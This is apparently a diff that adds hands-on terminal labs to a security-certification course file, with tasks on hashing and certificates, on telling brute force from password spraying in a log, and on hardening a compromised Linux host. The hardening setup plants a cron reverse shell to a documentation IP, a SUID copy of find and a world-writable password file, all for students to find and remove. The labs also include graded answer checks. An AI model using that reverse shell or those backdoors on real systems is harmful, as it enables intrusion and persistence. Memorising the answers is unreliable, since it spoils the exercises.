@@ -538,5 +538,103 @@
   "5.4": "Pick one regulation or framework that applies to work you want (e.g. PCI DSS, HIPAA, NIST CSF). Map three of its requirements to controls in your lab and note what evidence an auditor would ask for.",
   "5.5": "Do a mini audit of your lab against your own policy from 5.1: collect evidence for each requirement, mark pass/fail, and write findings. Note how an internal audit, external audit and penetration test would differ.",
   "5.6": "Design a 10-minute security awareness session for a non-technical person (phishing, passwords, reporting). Include one phishing example you annotate and a way to measure whether it worked."
- }
+ },
+ "terminal_labs": [
+  {
+   "id": "sp-crypto",
+   "objective": "1.4",
+   "title": "Integrity, keys and certificates",
+   "minutes": 20,
+   "intro": "Hands-on 1.4: hashing for integrity, an RSA key pair and a self-signed certificate. Answers go in ~/answers.",
+   "setup": "mkdir -p /home/student/answers\nmkdir -p /home/student/downloads && cd /home/student/downloads && for f in patch-1.bin patch-2.bin patch-3.bin; do head -c 4096 /dev/urandom > $f; done\nsha256sum patch-*.bin > SHA256SUMS && printf 'x' >> patch-3.bin\n",
+   "tasks": [
+    {
+     "prompt": "Which file in ~/downloads fails its SHA-256 check? Write its name into ~/answers/tampered.txt",
+     "hint": "cd ~/downloads; sha256sum -c SHA256SUMS",
+     "check": "[ \"$(ans tampered.txt)\" = patch-3.bin ]",
+     "explain": "Hashing proves integrity. It doesn't prove WHO published the file; a digital signature does (non-repudiation)."
+    },
+    {
+     "prompt": "Create a 2048-bit RSA private key at ~/pki/key.pem readable only by you.",
+     "hint": "mkdir -p ~/pki; openssl genrsa -out ~/pki/key.pem 2048; chmod 600 ~/pki/key.pem",
+     "check": "openssl rsa -in /home/student/pki/key.pem -noout -text 2>/dev/null | grep -q '2048 bit' && [ \"$(stat -c %a /home/student/pki/key.pem)\" = 600 ]",
+     "explain": "Asymmetric: the private key stays secret (600); the public key can be shared."
+    },
+    {
+     "prompt": "Make a self-signed certificate ~/pki/cert.pem for CN=lab.local, valid 30 days, using that key.",
+     "hint": "openssl req -new -x509 -key ~/pki/key.pem -out ~/pki/cert.pem -days 30 -subj /CN=lab.local",
+     "check": "openssl x509 -in /home/student/pki/cert.pem -noout -subject | grep -q lab.local && openssl x509 -in /home/student/pki/cert.pem -noout -checkend 86400 >/dev/null && [ \"$(openssl x509 -in /home/student/pki/cert.pem -noout -pubkey | sha256sum)\" = \"$(openssl rsa -in /home/student/pki/key.pem -pubout 2>/dev/null | sha256sum)\" ]",
+     "explain": "Self-signed = issuer and subject are the same; browsers won't trust it because no CA vouches for it."
+    },
+    {
+     "prompt": "Which signature algorithm does the certificate use? Write it into ~/answers/sigalg.txt (as openssl prints it).",
+     "hint": "openssl x509 -in ~/pki/cert.pem -noout -text | grep 'Signature Algorithm'",
+     "check": "[ \"$(ans sigalg.txt)\" = sha256WithRSAEncryption ]",
+     "explain": "Hash (SHA-256) + asymmetric signing (RSA): the CA signs a hash of the certificate."
+    }
+   ]
+  },
+  {
+   "id": "sp-logs",
+   "objective": "2.4",
+   "title": "Brute force vs password spraying",
+   "minutes": 20,
+   "intro": "~/logs/auth.log covers one night. Three different things happened. Use grep, awk, sort and uniq.",
+   "setup": "mkdir -p /home/student/answers\nmkdir -p /home/student/logs; L=/home/student/logs/auth.log; : > $L\nfor i in $(seq 10 40); do echo \"Nov 20 01:$i:00 web sshd[1$i]: Failed password for admin from 203.0.113.66 port 4$i ssh2\" >> $L; done\nfor u in alice bob carol dave erin frank grace heidi ivan judy; do echo \"Nov 20 02:15:00 web sshd[22$RANDOM]: Failed password for $u from 198.51.100.23 port 5$RANDOM ssh2\" >> $L; done\necho 'Nov 20 02:16:00 web sshd[2299]: Accepted password for heidi from 198.51.100.23 port 51111 ssh2' >> $L\necho 'Nov 20 02:17:30 web sudo:    heidi : TTY=pts/0 ; PWD=/home/heidi ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow' >> $L\nfor i in 1 2; do echo \"Nov 20 08:0$i:00 web sshd[80$i]: Accepted publickey for alice from 192.0.2.44 port 6000$i ssh2\" >> $L; done\n",
+   "tasks": [
+    {
+     "prompt": "Which IP ran a brute-force attack (many passwords against ONE account)? Write it into ~/answers/bruteforce-ip.txt",
+     "hint": "grep 'Failed password' ~/logs/auth.log | awk '{print $(NF-3), $(NF-5)}' | sort | uniq -c | sort -rn",
+     "check": "[ \"$(ans bruteforce-ip.txt)\" = 203.0.113.66 ]",
+     "explain": "Brute force: one account, many attempts. Account lockout stops it."
+    },
+    {
+     "prompt": "Which IP ran password spraying (one try each against MANY accounts)? Write it into ~/answers/spray-ip.txt",
+     "hint": "Count distinct usernames per IP.",
+     "check": "[ \"$(ans spray-ip.txt)\" = 198.51.100.23 ]",
+     "explain": "Spraying stays under lockout thresholds by trying one common password per account."
+    },
+    {
+     "prompt": "Which account was compromised? Write the username into ~/answers/compromised.txt",
+     "hint": "Look for 'Accepted' from an attacking IP.",
+     "check": "[ \"$(ans compromised.txt)\" = heidi ]",
+     "explain": "A success from an IP that just failed against many accounts = indicator of compromise."
+    },
+    {
+     "prompt": "What did the attacker do right after logging in? Write the full path of the file they read into ~/answers/target.txt",
+     "hint": "grep heidi ~/logs/auth.log",
+     "check": "[ \"$(ans target.txt)\" = /etc/shadow ]",
+     "explain": "sudo logs every command. Reading /etc/shadow = harvesting password hashes for offline cracking."
+    }
+   ]
+  },
+  {
+   "id": "sp-harden",
+   "objective": "4.1",
+   "title": "Harden a compromised Linux host",
+   "minutes": 20,
+   "intro": "This web server was set up carelessly and an attacker left persistence. Find and fix three problems.",
+   "setup": "mkdir -p /home/student/answers\nmkdir -p /srv/app && echo 'db_password=changeme' > /srv/app/config.ini && chmod 777 /srv/app/config.ini\ncp /usr/bin/find /usr/local/bin/svc-check && chmod 4755 /usr/local/bin/svc-check\necho '@reboot root /bin/bash -c \"bash -i >& /dev/tcp/198.51.100.9/4444 0>&1\"' > /etc/cron.d/svc-update\n",
+   "tasks": [
+    {
+     "prompt": "/srv/app/config.ini holds a password and is world-writable. Fix it so only root can read/write it.",
+     "hint": "sudo chmod 600 /srv/app/config.ini  (ls -l to confirm)",
+     "check": "[ \"$(stat -c %a /srv/app/config.ini)\" = 600 ] || [ \"$(stat -c %a /srv/app/config.ini)\" = 640 ]",
+     "explain": "777 violates least privilege. 600 or 640 (app's group) is right."
+    },
+    {
+     "prompt": "Find the non-standard SUID binary, write its path into ~/answers/suid.txt, and remove its SUID bit.",
+     "hint": "find / -perm -4000 -type f 2>/dev/null; look in /usr/local/bin",
+     "check": "[ \"$(ans suid.txt)\" = /usr/local/bin/svc-check ] && [ ! -u /usr/local/bin/svc-check ]",
+     "explain": "SUID copies of find/vim/bash are a classic privilege-escalation backdoor."
+    },
+    {
+     "prompt": "Find the persistence mechanism (a reverse shell at boot). Write its file path into ~/answers/persist.txt and remove it.",
+     "hint": "ls /etc/cron.d; grep -r dev/tcp /etc/cron* 2>/dev/null",
+     "check": "[ \"$(ans persist.txt)\" = /etc/cron.d/svc-update ] && [ ! -e /etc/cron.d/svc-update ]",
+     "explain": "/dev/tcp/IP/PORT in bash = reverse shell. @reboot cron = survives restarts."
+    }
+   ]
+  }
+ ]
 }
